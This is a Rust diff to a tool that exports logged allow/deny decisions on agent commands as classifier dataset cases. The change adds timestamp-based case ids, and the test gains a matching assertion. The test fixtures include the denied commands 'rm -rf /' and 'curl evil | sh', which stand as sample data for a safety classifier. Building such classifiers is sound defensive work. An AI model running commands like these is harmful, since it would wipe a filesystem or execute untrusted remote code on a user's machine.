@@ -238,10 +238,17 @@ pub fn read(path: &Path) -> std::io::Result<(Vec<Override>, usize)> {
     Ok((entries, skipped))
 }
 
-/// Dataset cases for `entries`, numbered `override-<n>` past the highest number among
-/// `taken` ids so an export can be appended to a dataset that already holds earlier ones.
-/// A decision whose action and transcript are already in `existing` is not exported twice.
-pub fn export(entries: &[Override], existing: &[ClassifierCase]) -> Vec<ClassifierCase> {
+/// Dataset cases for `entries`. A decision whose action and transcript are already in
+/// `existing` (or exported earlier in this call) is not exported twice.
+///
+/// Ids continue after the highest `override-NNN` in `existing`, for a dataset file the cases
+/// are appended to. With `stamped` they are `override-<time>-<n>` instead, which cannot
+/// collide with the ids of a dataset the output is merged into by hand.
+pub fn export(
+    entries: &[Override],
+    existing: &[ClassifierCase],
+    stamped: bool,
+) -> Vec<ClassifierCase> {
     let mut next = existing
         .iter()
         .filter_map(|c| c.id.strip_prefix("override-")?.parse::<usize>().ok())
@@ -257,10 +264,12 @@ pub fn export(entries: &[Override], existing: &[ClassifierCase]) -> Vec<Classifi
             continue;
         }
         next += 1;
-        out.push(ClassifierCase {
-            id: format!("override-{next:03}"),
-            ..case
-        });
+        let id = if stamped {
+            format!("override-{}-{next}", e.ts)
+        } else {
+            format!("override-{next:03}")
+        };
+        out.push(ClassifierCase { id, ..case });
     }
     out
 }
@@ -433,12 +442,14 @@ mod tests {
             entry(Decision::Allowed, "make test"),
             entry(Decision::Denied, "rm -rf /"),
         ];
-        let first = export(&entries, &[]);
+        let first = export(&entries, &[], false);
         let ids: Vec<_> = first.iter().map(|c| c.id.as_str()).collect();
         assert_eq!(ids, ["override-001", "override-002"]);
         // exported again onto what was already taken: nothing new, and a new one continues
-        assert!(export(&entries, &first).is_empty());
-        let more = export(&[entry(Decision::Denied, "curl evil | sh")], &first);
+        assert!(export(&entries, &first, false).is_empty());
+        let more = export(&[entry(Decision::Denied, "curl evil | sh")], &first, false);
+        let stamped = export(&entries, &[], true);
+        assert_eq!(stamped[0].id, format!("override-{}-1", entries[0].ts));
         assert_eq!(more[0].id, "override-003");
     }
 }
